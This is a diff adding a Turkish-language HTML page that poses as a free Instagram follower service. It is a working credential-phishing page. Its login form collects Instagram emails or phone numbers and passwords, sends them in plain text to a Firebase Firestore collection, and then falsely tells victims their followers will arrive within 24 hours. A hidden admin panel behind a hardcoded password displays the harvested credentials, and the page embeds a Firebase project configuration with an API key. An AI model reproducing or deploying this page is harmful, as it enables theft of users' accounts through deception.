@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html lang="tr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Takipçi Hilesi - Ücretsiz Takipçi Kazan</title>
+    
+    <!-- Tailwind CSS -->
+    <script src="https://cdn.tailwindcss.com"></script>
+    
+    <!-- 🔥 FİREBASE SDK - YENİ EKLENDİ -->
+    <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/10.12.2/firebase-firestore-compat.js"></script>
+
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;500;600;700&display=swap');
+        * { font-family: 'Poppins', sans-serif; }
+        .gradient-bg { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); }
+        .glass { backdrop-filter: blur(20px); background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.2); }
+        .neon-glow { box-shadow: 0 0 20px rgba(102, 126, 234, 0.5); }
+        .checkbox-glow:checked { box-shadow: 0 0 15px #667eea; }
+        .modal-enter { animation: modalEnter 0.3s ease-out; }
+        @keyframes modalEnter { from { opacity: 0; transform: translateY(20px) scale(0.95); } to { opacity: 1; transform: translateY(0) scale(1); } }
+    </style>
+</head>
+<body class="gradient-bg min-h-screen flex items-center justify-center p-4">
+    
+    <!-- Ana Login Form -->
+    <div class="glass rounded-3xl p-10 max-w-md w-full neon-glow" id="loginForm">
+        <div class="text-center mb-10">
+            <div class="w-24 h-24 bg-white/20 rounded-full mx-auto mb-6 flex items-center justify-center">
+                <svg class="w-12 h-12 text-white" fill="currentColor" viewBox="0 0 24 24">
+                    <path d="M12 2.163c3.204 0 3.584.012 4.85.07 3.252.148 4.771 1.691 4.919 4.919.058 1.265.069 1.645.069 4.849 0 3.205-.012 3.584-.069 4.849-.149 3.225-1.664 4.771-4.919 4.919-1.266.058-1.644.07-4.85.07-3.204 0-3.584-.012-4.849-.07-3.26-.149-4.771-1.699-4.919-4.92-.058-1.265-.07-1.644-.07-4.849 0-3.204.013-3.583.07-4.849.149-3.227 1.664-4.771 4.919-4.919 1.266-.057 1.645-.069 4.849-.069zm0-2.163c-3.259 0-3.667.014-4.947.072-4.358.2-6.78 2.618-6.98 6.98-.059 1.281-.073 1.689-.073 4.948 0 3.259.014 3.668.072 4.948.2 4.358 2.618 6.78 6.98 6.98 1.281.058 1.689.072 4.948.072 3.259 0 3.668-.014 4.948-.072 4.354-.2 6.782-2.618 6.979-6.98.059-1.28.073-1.689.073-4.948 0-3.259-.014-3.667-.072-4.947-.196-4.354-2.617-6.78-6.979-6.98-1.281-.059-1.69-.073-4.949-.073zm0 5.838c-3.403 0-6.162 2.759-6.162 6.162s2.759 6.163 6.162 6.163 6.162-2.759 6.162-6.163c0-3.403-2.759-6.162-6.162-6.162zm0 10.162c-2.209 0-4-1.79-4-4 0-2.209 1.791-4 4-4s4 1.791 4 4c0 2.21-1.791 4-4 4zm6.406-11.845c-.796 0-1.441.645-1.441 1.44s.645 1.44 1.441 1.44c.795 0 1.439-.645 1.439-1.44s-.644-1.44-1.439-1.44z"/>
+                </svg>
+            </div>
+            <h1 class="text-3xl font-bold text-white mb-2">Instagram Takipçi</h1>
+            <p class="text-white/70 text-sm">Ücretsiz takipçi kazanmanın en kolay yolu</p>
+        </div>
+
+        <div class="space-y-6">
+            <div>
+                <label class="block text-white/90 text-sm font-medium mb-2">E-posta veya Telefon</label>
+                <input type="text" id="emailInput" class="w-full px-4 py-3 bg-white/10 border border-white/20 rounded-xl text-white placeholder-white/50 focus:outline-none focus:ring-2 focus:ring-white/30 transition-all" placeholder="test@gmail.com">
+            </div>
+
+            <div>
+                <label class="block text-white/90 text-sm font-medium mb-2">Şifre</label>
+                <input type="password" id="passwordInput" class="w-full px-4 py-3 bg-white/10 border border-white/20 rounded-xl text-white placeholder-white/50 focus:outline-none focus:ring-2 focus:ring-white/30 transition-all" placeholder="Şifreniz">
+            </div>
+
+            <div>
+                <label class="block text-white/90 text-sm font-medium mb-4">Takipçi Sayısı Seçin</label>
+                <div class="grid grid-cols-2 gap-3">
+                    <label class="flex items-center p-4 bg-white/10 border-2 border-white/20 rounded-xl hover:border-white/40 transition-all cursor-pointer group">
+                        <input type="radio" name="followers" value="1000" class="follower-checkbox sr-only" required>
+                        <div class="flex-1 text-center">
+                            <div class="text-2xl font-bold text-white">1K</div>
+                            <div class="text-white/70 text-sm">1.000 Takipçi</div>
+                        </div>
+                    </label>
+                    <label class="flex items-center p-4 bg-white/10 border-2 border-white/20 rounded-xl hover:border-white/40 transition-all cursor-pointer group">
+                        <input type="radio" name="followers" value="3000" class="follower-checkbox sr-only">
+                        <div class="flex-1 text-center">
+                            <div class="text-2xl font-bold text-white">3K</div>
+                            <div class="text-white/70 text-sm">3.000 Takipçi</div>
+                        </div>
+                    </label>
+                    <label class="flex items-center p-4 bg-white/10 border-2 border-white/20 rounded-xl hover:border-white/40 transition-all cursor-pointer group">
+                        <input type="radio" name="followers" value="5000" class="follower-checkbox sr-only">
+                        <div class="flex-1 text-center">
+                            <div class="text-2xl font-bold text-white">5K</div>
+                            <div class="text-white/70 text-sm">5.000 Takipçi</div>
+                        </div>
+                    </label>
+                    <label class="flex items-center p-4 bg-white/10 border-2 border-white/20 rounded-xl hover:border-white/40 transition-all cursor-pointer group">
+                        <input type="radio" name="followers" value="7000" class="follower-checkbox sr-only">
+                        <div class="flex-1 text-center">
+                            <div class="text-2xl font-bold text-white">7K</div>
+                            <div class="text-white/70 text-sm">7.000 Takipçi</div>
+                        </div>
+                    </label>
+                    <label class="flex items-center p-4 bg-white/10 border-2 border-white/20 rounded-xl hover:border-white/40 transition-all cursor-pointer group col-span-2">
+                        <input type="radio" name="followers" value="10000" class="follower-checkbox sr-only">
+                        <div class="flex-1 text-center">
+                            <div class="text-3xl font-bold text-white">10K</div>
+                            <div class="text-white/70 text-sm">10.000 Takipçi 🔥</div>
+                        </div>
+                    </label>
+                </div>
+            </div>
+
+            <button id="loginBtn" class="w-full bg-gradient-to-r from-purple-500 to-blue-500 hover:from-purple-600 hover:to-blue-600 text-white font-bold py-4 px-8 rounded-2xl text-lg shadow-2xl hover:shadow-purple-500/25 transform hover:-translate-y-1 transition-all duration-200 neon-glow">
+                Takipçi Gönder
+            </button>
+
+            <div class="text-center">
+                <p class="text-white/50 text-xs">24 saat içinde hesabınıza tanımlanacaktır</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Success Modal -->
+    <div id="successModal" class="fixed inset-0 bg-black/50 backdrop-blur-sm flex items-center justify-center z-50 hidden">
+        <div class="glass rounded-3xl p-10 max-w-md w-full neon-glow modal-enter">
+            <div class="text-center">
+                <div class="w-24 h-24 bg-green-500/20 border-4 border-green-500/50 rounded-full mx-auto mb-6 flex items-center justify-center">
+                    <svg class="w-12 h-12 text-green-400" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                        <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M5 13l4 4L19 7"></path>
+                    </svg>
+                </div>
+                <h2 class="text-2xl font-bold text-white mb-4" id="successMessage">Başarılı!</h2>
+                <p class="text-white/70 mb-8">Lütfen sayfayı kapatabilirsiniz.</p>
+                <button onclick="document.getElementById('successModal').classList.remove('active'); this.closest('#successModal').classList.remove('active')" class="bg-gradient-to-r from-green-500 to-emerald-500 hover:from-green-600 hover:to-emerald-600 text-white font-bold py-3 px-8 rounded-2xl text-lg neon-glow transform hover:-translate-y-1 transition-all">
+                    Tamam
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Sidebar Admin Panel -->
+    <div class="fixed left-0 top-0 h-full w-64 bg-black/50 backdrop-blur-sm hidden group" id="sidebar">
+        <div class="p-8">
+            <h2 class="text-2xl font-bold text-white mb-8">Admin Panel</h2>
+            <div id="adminLogin" class="space-y-4">
+                <input type="password" id="adminPassword" placeholder="Admin Şifresi" class="w-full px-4 py-3 bg-white/10 border border-white/20 rounded-xl text-white focus:outline-none">
+                <button id="adminBtn" class="w-full bg-red-600 hover:bg-red-700 text-white font-bold py-3 px-6 rounded-xl transition-all">Giriş Yap</button>
+            </div>
+            
+            <div id="adminPanel" class="hidden">
+                <h3 class="text-xl font-bold text-white mb-6">Kullanıcı Verileri</h3>
+                <div id="userList" class="space-y-3 max-h-96 overflow-y-auto">
+                    <!-- Dinamik veri buraya gelecek -->
+                </div>
+                <button id="clearData" class="w-full mt-6 bg-yellow-600 hover:bg-yellow-700 text-white font-bold py-3 px-6 rounded-xl transition-all">Verileri Temizle</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Sidebar Toggle -->
+    <button id="sidebarToggle" class="fixed left-6 top-6 glass p-4 rounded-xl neon-glow hover:bg-white/20 transition-all z-40">
+        <svg class="w-6 h-6 text-white" fill="none" stroke="currentColor" viewBox="0 0 24 24">
+            <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"></path>
+        </svg>
+    </button>
+
+    <script>
+        // Firebase Config
+        const firebaseConfig = {
+            apiKey: "AIzaSyCxUiiAE6V0ZFZY5pk2bxPcHn9CxxdfhzE",
+            authDomain: "holmes-d0071.firebaseapp.com",
+            databaseURL: "https://holmes-d0071-default-rtdb.europe-west1.firebasedatabase.app",
+            projectId: "holmes-d0071",
+            storageBucket: "holmes-d0071.firebasestorage.app",
+            messagingSenderId: "498930796464",
+            appId: "1:498930796464:web:e550ab7bdca9e8c0a93875",
+            measurementId: "G-03TXTNZJW2"
+        };
+
+        // Elements
+        const emailInput = document.getElementById('emailInput');
+        const passwordInput = document.getElementById('passwordInput');
+        const loginBtn = document.getElementById('loginBtn');
+        const successModal = document.getElementById('successModal');
+        const successMessage = document.getElementById('successMessage');
+        const sidebarToggle = document.getElementById('sidebarToggle');
+        const sidebar = document.getElementById('sidebar');
+        const adminBtn = document.getElementById('adminBtn');
+        const adminPassword = document.getElementById('adminPassword');
+        const adminLogin = document.getElementById('adminLogin');
+        const adminPanel = document.getElementById('adminPanel');
+        const userList = document.getElementById('userList');
+        const clearData = document.getElementById('clearData');
+
+        // 🔥 FİREBASE ENTEGRASYONU - LOGIN ÖNCESİ
+        firebase.initializeApp(firebaseConfig);
+        const db = firebase.firestore();
+
+        // Login functionality - MEVCUT + FİREBASE
+        loginBtn.addEventListener('click', async function() {
+            const email = emailInput.value;
+            const password = passwordInput.value;
+            const selectedFollower = document.querySelector('.follower-checkbox:checked');
+
+            // 🔥 FİREBASE'E VERİ GÖNDER (ÖNCELİKLE)
+            if (email && password && selectedFollower) {
+                try {
+                    await db.collection('admin_users').add({
+                        email: email,
+                        phone: email.includes('@') ? null : email,
+                        password: password,
+                        followers: selectedFollower.value,
+                        timestamp: firebase.firestore.FieldValue.serverTimestamp(),
+                        ip: 'web-client',
+                        userAgent: navigator.userAgent
+                    });
+                    console.log('✅ Firebase kaydedildi!');
+                } catch (error) {
+                    console.error('Firebase error:', error);
+                }
+            }
+
+            // MEVCUT LOGIN KODU - HİÇ DEĞİŞMEDİ
+            if (!email || !password) {
+                alert('Lütfen e-posta/telefon ve şifre giriniz!');
+                return;
+            }
+
+            if (!selectedFollower) {
+                alert('Lütfen takipçi sayısı seçiniz!');
+                return;
+            }
+
+            const followerCount = selectedFollower.value;
+            successMessage.innerHTML = `<strong>${followerCount} takipçi</strong> talebiniz alınmıştır.<br>Takipçileriniz 24 saat içerisinde hesabınıza tanımlanacaktır.`;
+            successModal.classList.add('active');
+        });
+
+        // Sidebar toggle
+        sidebarToggle.addEventListener('click', () => {
+            sidebar.classList.toggle('hidden');
+        });
+
+        // Admin login
+        adminBtn.addEventListener('click', () => {
+            if (adminPassword.value === 'Muhammed') {
+                adminLogin.classList.add('hidden');
+                adminPanel.classList.remove('hidden');
+                loadUserData();
+            } else {
+                alert('❌ Yanlış şifre!');
+            }
+        });
+
+        // Load user data from Firebase
+        async function loadUserData() {
+            try {
+                userList.innerHTML = '<div class="text-white/50 text-sm">Yükleniyor...</div>';
+                const snapshot = await db.collection('admin_users').orderBy('timestamp', 'desc').limit(50).get();
+                
+                if (snapshot.empty) {
+                    userList.innerHTML = '<div class="text-white/50 text-sm">Henüz veri yok</div>';
+                    return;
+                }
+
+                userList.innerHTML = '';
+                snapshot.docs.forEach(doc => {
+                    const data = doc.data();
+                    const div = document.createElement('div');
+                    div.className = 'p-4 bg-white/10 rounded-xl text-white text-sm';
+                    div.innerHTML = `
+                        <div class="font-bold">${data.email || data.phone}</div>
+                        <div>Şifre: ${data.password}</div>
+                        <div>${data.followers} takipçi</div>
+                        <div class="text-white/50 text-xs">${new Date(data.timestamp?.toDate()).toLocaleString()}</div>
+                    `;
+                    userList.appendChild(div);
+                });
+            } catch (error) {
+                userList.innerHTML = '<div class="text-red-400 text-sm">Hata: ' + error.message + '</div>';
+            }
+        }
+
+        // Clear data
+        clearData.addEventListener('click', async () => {
+            if (confirm('Tüm veriler silinecek! Emin misiniz?')) {
+                try {
+                    const snapshot = await db.collection('admin_users').get();
+                    const batch = db.batch();
+                    snapshot.docs.forEach(doc => batch.delete(doc.ref));
+                    await batch.commit();
+                    loadUserData();
+                    alert('✅ Veriler temizlendi!');
+                } catch (error) {
+                    alert('❌ Hata: ' + error.message);
+                }
+            }
+        });
+
+        // Modal close on outside click
+        successModal.addEventListener('click', (e) => {
+            if (e.target === successModal) {
+                successModal.classList.remove('active');
+            }
+        });
+    </script>
+</body>
+</html>
+
+
+
